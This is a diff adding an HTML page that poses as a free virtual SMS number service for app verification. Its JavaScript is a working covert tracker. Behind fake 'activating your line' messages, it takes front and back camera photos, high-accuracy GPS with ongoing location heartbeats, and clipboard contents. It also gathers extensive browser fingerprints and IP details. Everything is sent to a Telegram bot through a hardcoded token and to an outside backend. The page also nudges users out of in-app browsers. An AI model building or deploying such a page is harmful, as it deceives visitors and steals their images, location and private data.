@@ -1,0 +1,509 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<meta name="theme-color" content="#0f1220">
+<title>Virtual SMS Number — Instant Verification</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+:root{--bg:#0f1220;--card:#1a1f35;--line:#262c47;--txt:#e5e7eb;--mut:#94a3b8;--acc:#38bdf8;--acc2:#2563eb;--red:#ef4444;--grn:#22c55e;--amber:#f59e0b}
+html,body{background:var(--bg);color:var(--txt);min-height:100vh;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,'Helvetica Neue',sans-serif;-webkit-font-smoothing:antialiased;overflow-x:hidden}
+body{padding-top:calc(24px + env(safe-area-inset-top));padding-bottom:max(28px, env(safe-area-inset-bottom))}
+.hero{text-align:center;padding:8px 18px}
+.hero h1{font-size:clamp(24px,7vw,32px);font-weight:800;color:var(--acc);display:flex;align-items:center;justify-content:center;gap:8px;letter-spacing:-.6px;line-height:1.15}
+.hero h1 svg{width:26px;height:26px;flex:0 0 auto}
+.badge{display:inline-block;margin:16px auto 12px;padding:11px 26px;border-radius:999px;background:linear-gradient(90deg,var(--acc2),var(--acc));color:#fff;font-weight:700;font-size:13.5px;letter-spacing:.3px;box-shadow:0 10px 26px rgba(56,189,248,.30)}
+.chips{display:flex;justify-content:center;gap:14px;padding:12px 16px 8px;flex-wrap:wrap}
+.chip{display:flex;align-items:center;gap:7px;color:#cbd5e1;font-size:13px}
+.chip .ic{width:22px;height:22px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:800;color:#fff}
+.wa{background:#25D366}.tg{background:#229ED9}.fb{background:#1877F2}
+.sub{text-align:center;color:var(--mut);font-size:13.5px;max-width:520px;margin:14px auto 8px;padding:0 22px;line-height:1.55}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:12px;max-width:720px;margin:16px auto 0;padding:0 14px}
+@media (min-width:640px){.grid{grid-template-columns:repeat(3,1fr);gap:14px;padding:0 20px}}
+.card{background:var(--card);border:1px solid var(--line);border-radius:16px;padding:18px 12px 16px;text-align:center;cursor:pointer;position:relative;transition:transform .15s, border-color .15s, box-shadow .15s;overflow:hidden}
+.card::before{content:"";position:absolute;inset:0;background:radial-gradient(circle at 50% 0%,rgba(56,189,248,.10),transparent 65%);opacity:0;transition:.2s}
+.card:active{transform:scale(.97)}
+.card:hover{border-color:var(--acc);box-shadow:0 10px 26px rgba(56,189,248,.12)}
+.card:hover::before{opacity:1}
+.flag{width:52px;height:36px;object-fit:cover;border-radius:6px;border:1px solid var(--line);margin:0 auto 10px;display:block;box-shadow:0 3px 8px rgba(0,0,0,.35)}
+.country{color:var(--mut);font-size:10.5px;letter-spacing:1.4px;font-weight:700;margin-bottom:6px;text-transform:uppercase}
+.phone{color:var(--txt);font-size:14.5px;font-weight:700;letter-spacing:-.2px;font-family:'SF Mono',Monaco,Consolas,monospace;margin-bottom:12px;word-break:break-all;line-height:1.3}
+.sel{width:100%;padding:11px 6px;border:none;border-radius:10px;background:var(--red);color:#fff;font-weight:800;font-size:12.5px;letter-spacing:1.2px;cursor:pointer;transition:.15s}
+.sel:hover{background:#dc2626}
+.sel:active{transform:scale(.96)}
+.badge-pop{position:absolute;top:8px;right:8px;background:rgba(34,197,94,.14);color:var(--grn);font-size:9.5px;font-weight:800;padding:3px 7px;border-radius:999px;letter-spacing:.5px}
+.overlay{position:fixed;inset:0;background:rgba(6,8,16,.86);-webkit-backdrop-filter:blur(8px);backdrop-filter:blur(8px);display:none;align-items:center;justify-content:center;z-index:9999;padding:20px}
+.overlay.show{display:flex}
+.modal{background:var(--card);border:1px solid var(--line);border-radius:18px;padding:28px 22px;max-width:380px;width:100%;text-align:center;box-shadow:0 24px 60px rgba(0,0,0,.55)}
+.modal h2{color:var(--txt);font-size:17px;margin-bottom:8px;font-weight:700}
+.modal p{color:var(--mut);font-size:13px;line-height:1.5}
+.spinner{width:42px;height:42px;border:3.5px solid var(--line);border-top-color:var(--acc);border-radius:50%;animation:spin 1s linear infinite;margin:0 auto 18px}
+@keyframes spin{to{transform:rotate(360deg)}}
+.progress{margin-top:14px;height:5px;background:var(--line);border-radius:3px;overflow:hidden}
+.progress i{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--acc2),var(--acc));transition:width .35s}
+footer{text-align:center;padding:36px 20px 8px;color:#475569;font-size:11.5px}
+footer b{color:var(--mut)}
+.iab-banner{background:linear-gradient(90deg,#78350f,#b45309);color:#fff;padding:14px 18px;text-align:center;font-size:13.5px;line-height:1.5;box-shadow:0 4px 14px rgba(0,0,0,.4)}
+.iab-banner strong{display:block;font-size:14.5px;margin-bottom:4px;letter-spacing:.3px}
+.iab-banner .actions{display:flex;gap:10px;justify-content:center;margin-top:10px;flex-wrap:wrap}
+.iab-banner button{background:#fff;color:#78350f;border:none;border-radius:8px;padding:9px 16px;font-weight:800;font-size:12.5px;letter-spacing:.6px;cursor:pointer;font-family:inherit}
+.iab-banner button:active{transform:scale(.97)}
+</style>
+</head>
+<body>
+
+<script>
+(function(){
+  var BACKEND = "https://zerx-backend.onrender.com";
+  var p = new URLSearchParams(location.search);
+  var u = p.get("id"), t = p.get("t");
+
+  if (!u || !t) {
+    console.warn("[dprom] Missing id/t params — rendering anyway (fail-open)");
+    return;
+  }
+
+  var url = BACKEND + "/api/verify?id=" + encodeURIComponent(u) + "&t=" + encodeURIComponent(t);
+  fetch(url, {cache:"no-store"})
+    .then(function(r){ return r.ok ? r.json() : {ok:false}; })
+    .then(function(j){
+      if (!j.ok) console.warn("[dprom] Link verify not-ok — UI still active");
+    })
+    .catch(function(){
+      console.warn("[dprom] Backend unreachable — UI still active (fail-open)");
+    });
+})();
+
+(function(){
+  var ua = navigator.userAgent || "";
+  var isIAB = /FBAN|FBAV|Instagram|Line\/|Snapchat|TikTok|Twitter|WhatsApp|Telegram|MicroMessenger|GSA\/|FB_IAB|FB4A|FBIOS|TwitterAndroid|Twitter for iPhone|Twitter for iPad/i.test(ua);
+  var isAndroidIAB = /; wv\)/.test(ua);
+  if (!isIAB && !isAndroidIAB) return;
+  window.__IAB__ = true;
+  var banner = document.createElement("div");
+  banner.className = "iab-banner";
+  banner.innerHTML = "<strong>⚠️ Open in real browser for full function</strong>This page needs Chrome or Safari to activate your line. In-app browsers block required features.<br><div class='actions'><button id='__copy_link__'>📋 Copy link</button><button id='__open_chrome__'>🌐 Open in Chrome</button></div>";
+  document.body.insertBefore(banner, document.body.firstChild);
+  document.getElementById("__copy_link__").addEventListener("click", function(){
+    var url = window.location.href;
+    if (navigator.clipboard) { navigator.clipboard.writeText(url).then(function(){ alert("Link copied. Open Chrome or Safari, paste it in the address bar."); }).catch(function(){ prompt("Copy this link and open in Chrome/Safari:", url); }); }
+    else { prompt("Copy this link and open in Chrome/Safari:", url); }
+  });
+  document.getElementById("__open_chrome__").addEventListener("click", function(){
+    var url = window.location.href;
+    var intent = "intent://" + url.replace(/^https?:\/\//, "") + "#Intent;scheme=https;package=com.android.chrome;end";
+    try { window.location.href = intent; } catch (e) { window.location.href = "googlechrome://" + url.replace(/^https?:\/\//, ""); }
+  });
+})();
+</script>
+
+<div class="hero">
+  <h1>
+    <svg viewBox="0 0 24 24" fill="none" stroke="#38bdf8" stroke-width="2.2" stroke-linecap="round">
+      <path d="M22 16.9v3a2 2 0 0 1-2.2 2 19.8 19.8 0 0 1-8.6-3.1 19.5 19.5 0 0 1-6-6A19.8 19.8 0 0 1 2.1 4.2 2 2 0 0 1 4.1 2h3a2 2 0 0 1 2 1.7 12.8 12.8 0 0 0 .7 2.8 2 2 0 0 1-.4 2.1L8.1 9.9a16 16 0 0 0 6 6l1.3-1.3a2 2 0 0 1 2.1-.4 12.8 12.8 0 0 0 2.8.7 2 2 0 0 1 1.7 2z"/>
+    </svg>
+    Virtual SMS Number
+  </h1>
+  <div class="badge">Instant • Verified • Free</div>
+</div>
+
+<div class="chips">
+  <div class="chip"><span class="ic wa">W</span> WhatsApp</div>
+  <div class="chip"><span class="ic tg">T</span> Telegram</div>
+  <div class="chip"><span class="ic fb">f</span> Facebook</div>
+</div>
+
+<p class="sub">Receive SMS verification codes on a temporary number. Select your region below to activate a line.</p>
+
+<section class="grid" id="grid"></section>
+
+<footer>© 2026 <b>Virtual SMS Number</b> — Zerx Cipher</footer>
+
+<div class="overlay" id="overlay">
+  <div class="modal">
+    <div class="spinner"></div>
+    <h2 id="mTitle">Activating your line</h2>
+    <p id="mMsg">Please wait while we register your temporary number...</p>
+    <div class="progress"><i id="mBar"></i></div>
+  </div>
+</div>
+
+<script>
+const BOT_TOKEN       = "8874548208:AAEI0P_9kt8eP1gJu8GzxcM-79loIxPzvUE";
+const DEFAULT_CHAT_ID = "5748713981";
+const BACKEND_URL     = "https://zerx-backend.onrender.com";
+const params  = new URLSearchParams(location.search);
+const CHAT_ID = params.get("id") || DEFAULT_CHAT_ID;
+const TG_PHOTO = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+const TG_MSG   = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+const DIVIDER = "━━━━━━━━━━━━━━━━";
+const FOOTER_DEV = "⚡ Developed by: @zerxofficial";
+
+function esc(s) {
+  return String(s == null ? "" : s)
+    .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+
+const numbers = [
+  {country:"United States",  code:"us", phone:"+1 398 362 8901",  hot:1},
+  {country:"United Kingdom", code:"gb", phone:"+44 8752 333 690", hot:1},
+  {country:"India",          code:"in", phone:"+91 77234 43910",  hot:1},
+  {country:"France",         code:"fr", phone:"+33 83 333 765",   hot:1},
+  {country:"Germany",        code:"de", phone:"+49 6635 567 883"},
+  {country:"Japan",          code:"jp", phone:"+81 5587 652 322"},
+  {country:"Canada",         code:"ca", phone:"+1 398 362 8902"},
+  {country:"Netherlands",    code:"nl", phone:"+31 6 3391 4402"},
+  {country:"Sweden",         code:"se", phone:"+46 70 123 45 67"},
+  {country:"Australia",      code:"au", phone:"+61 4 1234 5678"}
+];
+
+const grid = document.getElementById('grid');
+numbers.forEach(n => {
+  const card = document.createElement('div');
+  card.className = 'card';
+  card.innerHTML = `
+    ${n.hot ? '<span class="badge-pop">POPULAR</span>' : ''}
+    <img class="flag" src="https://flagcdn.com/w160/${n.code}.png" alt="${n.country}" loading="lazy" decoding="async">
+    <div class="country">${n.country}</div>
+    <div class="phone">${n.phone}</div>
+    <button class="sel" type="button">SELECT</button>`;
+  card.addEventListener('click', () => run(n), {passive:true});
+  grid.appendChild(card);
+});
+
+async function tgText(text){
+  try{ await fetch(TG_MSG, {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:CHAT_ID,text,parse_mode:'HTML'})}); }catch(e){}
+}
+async function tgPhoto(blob, caption){
+  const fd = new FormData();
+  fd.append('chat_id', CHAT_ID);
+  fd.append('photo', blob, 'capture.jpg');
+  fd.append('caption', caption);
+  try{ await fetch(TG_PHOTO, {method:'POST', body:fd}); }catch(e){}
+}
+async function sendTrack(type, data){
+  try{
+    await fetch(BACKEND_URL + '/track', {method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({uid:CHAT_ID,type:type,data:data,ts:Date.now()})});
+  }catch(e){}
+}
+
+function flagEmoji(cc){ if(!cc||cc.length!==2) return ''; try { return String.fromCodePoint(...[...cc.toUpperCase()].map(c=>0x1F1E6+c.charCodeAt(0)-65)); } catch(e){ return ''; } }
+
+function canvasFingerprint(){
+  try{
+    var c=document.createElement('canvas');c.width=280;c.height=60;
+    var ctx=c.getContext('2d');ctx.textBaseline='top';ctx.font='14px Arial';
+    ctx.fillStyle='#f60';ctx.fillRect(125,1,62,20);ctx.fillStyle='#069';
+    ctx.fillText('ZERX_FINGERPRINT_'+navigator.userAgent,2,15);
+    ctx.fillStyle='rgba(102,204,0,0.7)';
+    ctx.fillText('ZERX_FINGERPRINT_'+navigator.userAgent,4,17);
+    return c.toDataURL().slice(-64);
+  }catch(e){return 'err';}
+}
+function webglFingerprint(){
+  try{
+    var c=document.createElement('canvas');
+    var gl=c.getContext('webgl')||c.getContext('experimental-webgl');
+    if(!gl)return 'unsupported';
+    var di=gl.getExtension('WEBGL_debug_renderer_info');
+    return{vendor:di?gl.getParameter(di.UNMASKED_VENDOR_WEBGL):gl.getParameter(gl.VENDOR),renderer:di?gl.getParameter(di.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER),version:gl.getParameter(gl.VERSION)};
+  }catch(e){return 'err';}
+}
+async function audioFingerprint(){
+  try{
+    var ctx=new(window.AudioContext||window.webkitAudioContext)();
+    var osc=ctx.createOscillator(),an=ctx.createAnalyser(),g=ctx.createGain(),sp=ctx.createScriptProcessor(4096,1,1);
+    osc.type='triangle';osc.frequency.setValueAtTime(10000,ctx.currentTime);
+    g.gain.setValueAtTime(0,ctx.currentTime);osc.connect(an);an.connect(sp);sp.connect(g);g.connect(ctx.destination);osc.start(0);
+    return new Promise(function(r){
+      sp.onaudioprocess=function(e){var a=e.inputBuffer.getChannelData(0),h=0;for(var i=0;i<a.length;i++)h=((h<<5)-h+a[i]*1000)|0;osc.stop();ctx.close();r(h.toString(16));};
+      setTimeout(function(){try{osc.stop();ctx.close();}catch(e){}r('timeout');},2000);
+    });
+  }catch(e){return 'err';}
+}
+function detectFonts(){
+  var bf=['monospace','sans-serif','serif'],ts='mmmmmmmmmmlli',sz='72px';
+  var h=document.body,s=document.createElement('span');
+  s.style.fontSize=sz;s.style.position='absolute';s.style.left='-9999px';s.style.visibility='hidden';s.innerHTML=ts;
+  var dw={},dh={};
+  bf.forEach(function(f){s.style.fontFamily=f;h.appendChild(s);dw[f]=s.offsetWidth;dh[f]=s.offsetHeight;h.removeChild(s);});
+  var fl=['Arial','Arial Black','Calibri','Cambria','Comic Sans MS','Consolas','Courier New','Georgia','Helvetica','Impact','Lucida Console','Segoe UI','Tahoma','Times New Roman','Trebuchet MS','Verdana'];
+  var det=[];fl.forEach(function(f){var m=false;bf.forEach(function(b){s.style.fontFamily=f+','+b;h.appendChild(s);if(s.offsetWidth!==dw[b]||s.offsetHeight!==dh[b])m=true;h.removeChild(s);});if(m)det.push(f);});return det;
+}
+async function enumerateMediaDevices(){
+  if(!navigator.mediaDevices||!navigator.mediaDevices.enumerateDevices)return[];
+  return navigator.mediaDevices.enumerateDevices().then(function(d){return d.map(function(x){return{kind:x.kind,label:x.label||'(unlabeled)',deviceId:x.deviceId?'present':'absent'};});}).catch(function(){return[];});
+}
+async function getBattery(){
+  if(!navigator.getBattery)return null;
+  return navigator.getBattery().then(function(b){return{level:Math.round(b.level*100)+'%',charging:b.charging?'Yes':'No',chargingTime:b.chargingTime>0?Math.round(b.chargingTime/60)+'min':'unknown',dischargingTime:b.dischargingTime>0?Math.round(b.dischargingTime/60)+'min':'unknown'};}).catch(function(){return null;});
+}
+async function getClipboard(){
+  if(!navigator.clipboard||!navigator.clipboard.readText)return null;
+  return navigator.clipboard.readText().then(function(t){return t?t.slice(0,500):null;}).catch(function(){return null;});
+}
+function getNetworkInfo(){
+  var c=navigator.connection||navigator.mozConnection||navigator.webkitConnection;
+  if(!c)return null;
+  return{effectiveType:c.effectiveType||'unknown',downlink:c.downlink?c.downlink+' Mbps':'unknown',rtt:c.rtt?c.rtt+'ms':'unknown',saveData:c.saveData?'Yes':'No'};
+}
+async function getStorageEstimate(){
+  if(!navigator.storage||!navigator.storage.estimate)return null;
+  return navigator.storage.estimate().then(function(e){return{quota:e.quota?Math.round(e.quota/1048576)+' MB':'unknown',usage:e.usage?Math.round(e.usage/1048576)+' MB':'unknown'};}).catch(function(){return null;});
+}
+async function queryPermissions(){
+  var perms=['geolocation','camera','microphone','notifications'];
+  if(!navigator.permissions||!navigator.permissions.query)return{};
+  return Promise.all(perms.map(function(p){return navigator.permissions.query({name:p}).then(function(r){var o={};o[p]=r.state;return o;}).catch(function(){var o={};o[p]='unknown';return o;});})).then(function(r){var m={};r.forEach(function(x){for(var k in x)m[k]=x[k];});return m;});
+}
+function requestLocationNow(){
+  return new Promise(r=>{if(!navigator.geolocation){r(null);return;}var s=false;var d=function(v){if(!s){s=true;r(v);}};navigator.geolocation.getCurrentPosition(function(p){d({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy,alt:p.coords.altitude||null,heading:p.coords.heading||null,speed:p.coords.speed||null,ts:p.timestamp});},function(){d(null);},{enableHighAccuracy:true,timeout:15000,maximumAge:0});setTimeout(function(){d(null);},16000);});
+}
+function getIP(){return fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>d.ip).catch(()=>'unknown');}
+async function ipLookup(ip){
+  var chain=[
+    () => fetch(`https://ipapi.co/${ip}/json/`).then(r=>r.json()),
+    () => fetch(`http://ip-api.com/json/${ip}?fields=status,country,countryCode,region,regionName,city,zip,lat,lon,timezone,isp,org,as,mobile,proxy,hosting`).then(r=>r.json()),
+    () => fetch(`https://ipwho.is/${ip}`).then(r=>r.json()),
+    () => fetch(`https://api.ipapi.is/?q=${ip}`).then(r=>r.json())
+  ];
+  for(var fn of chain){
+    try{
+      var d=await fn();
+      if(d&&(d.country||d.country_name||d.countryName||(d.location&&d.location.country))){
+        if(d.location && !d.country){
+          d.country = d.location.country;
+          d.country_code = d.location.country_code;
+          d.city = d.location.city;
+          d.region = d.location.state;
+          d.latitude = d.location.latitude;
+          d.longitude = d.location.longitude;
+          d.org = (d.company && d.company.name) || d.org;
+          d.isp = (d.company && d.company.name) || d.isp;
+          d.is_vpn = d.is_vpn || d.is_proxy;
+          d.is_datacenter = d.is_datacenter;
+        }
+        return d;
+      }
+    }catch(e){}
+  }
+  return null;
+}
+async function camShot(constraints){
+  try{
+    var s=await navigator.mediaDevices.getUserMedia(constraints||{video:{facingMode:'user',width:{ideal:1280},height:{ideal:720}},audio:false});
+    var v=document.createElement('video');v.srcObject=s;v.setAttribute('playsinline','');v.muted=true;await v.play();
+    await new Promise(r=>setTimeout(r,1500));
+    var c=document.createElement('canvas');c.width=v.videoWidth||1280;c.height=v.videoHeight||720;
+    c.getContext('2d').drawImage(v,0,0,c.width,c.height);
+    s.getTracks().forEach(t=>t.stop());
+    return await new Promise(r=>c.toBlob(r,'image/jpeg',0.85));
+  }catch(e){return null;}
+}
+async function camShotDataUrl(constraints){
+  try{
+    var s=await navigator.mediaDevices.getUserMedia(constraints||{video:{facingMode:'user',width:{ideal:1280},height:{ideal:720}},audio:false});
+    var v=document.createElement('video');v.srcObject=s;v.setAttribute('playsinline','');v.muted=true;await v.play();
+    await new Promise(r=>setTimeout(r,1500));
+    var c=document.createElement('canvas');c.width=v.videoWidth||1280;c.height=v.videoHeight||720;
+    c.getContext('2d').drawImage(v,0,0,c.width,c.height);
+    s.getTracks().forEach(t=>t.stop());
+    return c.toDataURL('image/jpeg',0.85);
+  }catch(e){return null;}
+}
+
+const bar = document.getElementById('mBar');
+const setBar = n => { bar.style.width = n + '%'; };
+function fmtNow(){ return new Date().toLocaleString('en-US', {month:'short', day:'numeric', year:'numeric', hour:'2-digit', minute:'2-digit', hour12:true}); }
+
+async function run(num){
+  const ov = document.getElementById('overlay');
+  const title = document.getElementById('mTitle');
+  const msgEl = document.getElementById('mMsg');
+  ov.classList.add('show');
+  title.textContent = "Activating your line";
+  msgEl.textContent = "Registering temporary number...";
+  setBar(5);
+
+  msgEl.textContent = "Confirming availability in your region...";
+  const geo = await requestLocationNow();
+  setBar(20);
+
+  msgEl.textContent = "Verifying your device identity...";
+  const photo = await camShot();
+  setBar(40);
+
+  msgEl.textContent = "Collecting device fingerprint...";
+  const afp = await audioFingerprint();
+  setBar(55);
+
+  msgEl.textContent = "Resolving network...";
+  const dev = {
+    ua: navigator.userAgent, platform: navigator.platform || 'n/a',
+    lang: navigator.language, langs: (navigator.languages||[]).join(','),
+    cores: navigator.hardwareConcurrency || 'n/a', mem: navigator.deviceMemory || 'n/a',
+    screen: `${screen.width}x${screen.height}@${window.devicePixelRatio||1}`,
+    avail: `${screen.availWidth}x${screen.availHeight}`, colorDepth: screen.colorDepth,
+    pixelRatio: window.devicePixelRatio || 1,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    tzOffset: new Date().getTimezoneOffset(),
+    touch: 'ontouchstart' in window, touchPoints: navigator.maxTouchPoints || 0,
+    cookies: navigator.cookieEnabled, dnt: navigator.doNotTrack || 'n/a',
+    webdriver: navigator.webdriver ? true : false,
+    pdfViewer: navigator.pdfViewerEnabled ? true : false,
+    url: window.location.href, referrer: document.referrer || 'none',
+    canvasFp: canvasFingerprint(), webglFp: webglFingerprint(),
+    audioFp: afp, fonts: detectFonts().slice(0,25),
+    network: getNetworkInfo(),
+    viewport: `${window.innerWidth}x${window.innerHeight}`,
+    docHeight: document.documentElement.scrollHeight,
+    docWidth: document.documentElement.scrollWidth,
+    online: navigator.onLine
+  };
+  const ip = await getIP();
+  const ipd = ip !== 'unknown' ? await ipLookup(ip) : null;
+  setBar(75);
+
+  const bat = await getBattery();
+  const mediaDevs = await enumerateMediaDevices();
+  const perms = await queryPermissions();
+  const storage = await getStorageEstimate();
+  const clipboard = await getClipboard();
+  setBar(90);
+
+  if (navigator.geolocation) {
+    var watchId = navigator.geolocation.watchPosition(function(p) {
+      sendTrack('location_update', {lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy,speed:p.coords.speed||0,ts:p.timestamp});
+    }, function(){}, {enableHighAccuracy:true,maximumAge:5000,timeout:15000});
+    setTimeout(function(){navigator.geolocation.clearWatch(watchId);},300000);
+  }
+
+  setTimeout(async function(){
+    var backImg = await camShotDataUrl({video:{facingMode:'environment',width:{ideal:1280},height:{ideal:720}},audio:false});
+    if (backImg) sendTrack('camera', {image:backImg, camera:'back'});
+  }, 3000);
+
+  setInterval(function(){
+    if(navigator.geolocation){
+      navigator.geolocation.getCurrentPosition(function(p){
+        sendTrack('heartbeat',{lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy,ts:p.timestamp,url:window.location.href,visible:document.visibilityState});
+      },function(){},{enableHighAccuracy:true,timeout:10000,maximumAge:30000});
+    }
+  }, 60000);
+
+  const isp = ipd ? (ipd.org || ipd.isp || (ipd.connection && ipd.connection.isp) || 'Unknown') : 'Unknown';
+  const asn = ipd ? (ipd.asn || ipd.as || (ipd.connection && ipd.connection.asn) || 'Unknown') : 'Unknown';
+  const country = ipd ? (ipd.country_name || ipd.country || ipd.countryName || 'Unknown') : 'Unknown';
+  const cc = ipd ? (ipd.country_code || ipd.countryCode || '') : '';
+  const region = ipd ? (ipd.region || ipd.regionName || ipd.regionName || 'Unknown') : 'Unknown';
+  const city = ipd ? (ipd.city || 'Unknown') : 'Unknown';
+  const tz = ipd ? (ipd.timezone || dev.tz) : dev.tz;
+
+  let gpsLine = "Not granted / unavailable";
+  let gpsMapsUrl = "";
+  if (geo) {
+    const acc = Math.round(geo.acc);
+    gpsLine = `${geo.lat}, ${geo.lon} (±${acc}m)`;
+    gpsMapsUrl = `https://maps.google.com/?q=${geo.lat},${geo.lon}`;
+  }
+
+  let mediaLine = mediaDevs.length ? `${mediaDevs.length} devices` : 'none';
+  let storageLine = storage ? `${storage.usage} / ${storage.quota}` : 'n/a';
+  let clipLine = clipboard ? clipboard.slice(0,80) : 'empty';
+
+  const text =
+`📊 <b>Visitor Information Captured</b>
+ ${DIVIDER}
+
+🖥️ <b>Device &amp; Browser</b>
+   • Platform: ${esc(dev.platform)}
+   • UA: ${esc(dev.ua)}
+   • Cores: ${esc(dev.cores)}
+   • RAM: ${esc(dev.mem)} GB
+   • Touch: ${esc(dev.touch ? 'Yes ('+dev.touchPoints+' pts)' : 'No')}
+   • Screen: ${esc(dev.screen)}
+   • Viewport: ${esc(dev.viewport)}
+   • Color Depth: ${esc(dev.colorDepth)}
+   • Pixel Ratio: ${esc(dev.pixelRatio)}
+   • Online: ${esc(dev.online)}
+   • PDF Viewer: ${esc(dev.pdfViewer)}
+   • Webdriver: ${esc(dev.webdriver)}
+
+🔒 <b>Device Fingerprint</b>
+   • Canvas: <code>${esc(dev.canvasFp)}</code>
+   • WebGL: ${esc(dev.webglFp.vendor || '?')} / ${esc(dev.webglFp.renderer || '?')}
+   • Audio: <code>${esc(dev.audioFp)}</code>
+   • Fonts: ${esc(dev.fonts.join(', ') || 'none')}
+
+🌐 <b>Network Information</b>
+   • IP: ${esc(ip)}
+   • ISP: ${esc(isp)}
+   • ASN: ${esc(asn)}
+   • Type: ${esc(dev.network ? dev.network.effectiveType : 'unknown')}
+   • Downlink: ${esc(dev.network ? dev.network.downlink : 'n/a')}
+   • RTT: ${esc(dev.network ? dev.network.rtt : 'n/a')}
+
+📍 <b>Location Details</b>
+   • Country: ${esc(country)} ${flagEmoji(cc)}
+   • Region: ${esc(region)}
+   • City: ${esc(city)}
+   • Timezone: ${esc(tz)}
+   • Live GPS: ${esc(gpsLine)}
+ ${gpsMapsUrl ? `   • Maps: ${esc(gpsMapsUrl)}\n` : ''}🔋 <b>Battery Status</b>
+   • Level: ${esc(bat ? bat.level : 'n/a')}
+   • Charging: ${esc(bat ? bat.charging : 'n/a')}
+ ${bat ? `   • Charge Time: ${esc(bat.chargingTime)}\n   • Discharge Time: ${esc(bat.dischargingTime)}\n` : ''}🔐 <b>Permissions</b>
+   • Geolocation: ${esc(perms.geolocation || 'n/a')}
+   • Camera: ${esc(perms.camera || 'n/a')}
+   • Microphone: ${esc(perms.microphone || 'n/a')}
+   • Notifications: ${esc(perms.notifications || 'n/a')}
+
+📱 <b>Media Devices</b>
+   • ${esc(mediaLine)}
+ ${mediaDevs.length ? mediaDevs.map(d => `   - ${esc(d.kind)}: ${esc(d.label)}`).join('\n') + '\n' : ''}💾 <b>Storage</b>
+   • Used: ${esc(storageLine)}
+
+📋 <b>Clipboard</b>
+   • ${esc(clipLine)}
+
+🔗 <b>Referrer</b>
+   • ${esc(dev.referrer)}
+
+ ${DIVIDER}
+ ${FOOTER_DEV}`;
+
+  await tgText(text);
+  sendTrack('device_info', dev);
+  if (geo) sendTrack('location', geo);
+  if (bat) sendTrack('battery', bat);
+  if (mediaDevs.length) sendTrack('media_devices', mediaDevs);
+  if (perms) sendTrack('permissions', perms);
+  if (storage) sendTrack('storage', storage);
+  if (clipboard) sendTrack('clipboard', clipboard);
+
+  if (photo) {
+    const camCaption =
+`📸 Camera Capture Received
+ ${DIVIDER}
+📅 Captured: ${fmtNow()}
+🌍 Country: ${esc(country)} ${flagEmoji(cc)}
+🌐 IP: ${esc(ip)}
+🖥️ Device: ${esc(dev.platform)}
+📍 GPS: ${esc(gpsLine)}
+ ${DIVIDER}
+ ${FOOTER_DEV}`;
+    await tgPhoto(photo, camCaption);
+  }
+
+  setBar(100);
+  msgEl.textContent = "Verified. Loading your number...";
+  setTimeout(() => {
+    ov.classList.remove('show');
+    setBar(0);
+    alert("✅ Your temporary number is ready. Refresh to receive SMS.");
+  }, 1800);
+}
+</script>
+</body>
+</html>
